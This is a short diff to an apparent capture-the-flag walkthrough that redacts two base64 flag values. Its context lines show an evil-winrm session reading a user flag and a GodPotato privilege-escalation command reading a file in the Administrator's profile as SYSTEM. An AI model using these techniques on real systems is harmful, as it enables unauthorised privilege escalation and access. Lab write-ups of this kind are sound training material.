@@ -434,7 +434,7 @@ C:.
 +---Saved Games
 \---Videos
 evil-winrm-py PS C:\Users\alice.wonderland> type Desktop/user.txt
-bWFkZV9pdF90aGlzX2Zhcgo=
+[REDACTED]
 ```
 
 ## Privilege Escalation - MSSQL + GodPotato
@@ -614,7 +614,7 @@ PS C:\ProgramData> .\GodPotato-NET4.exe -cmd "cmd /c type C:\Users\Administrator
 ...
 [*] CurrentUser: NT AUTHORITY\SYSTEM
 [*] process start with pid 2992
-YWxsIGFib3V0IHRoYXQgcm9vdCwgYm91dCB0aGF0IHJvb3QsIEpVU1QgREEK
+[REDACTED]
 ```
 
 
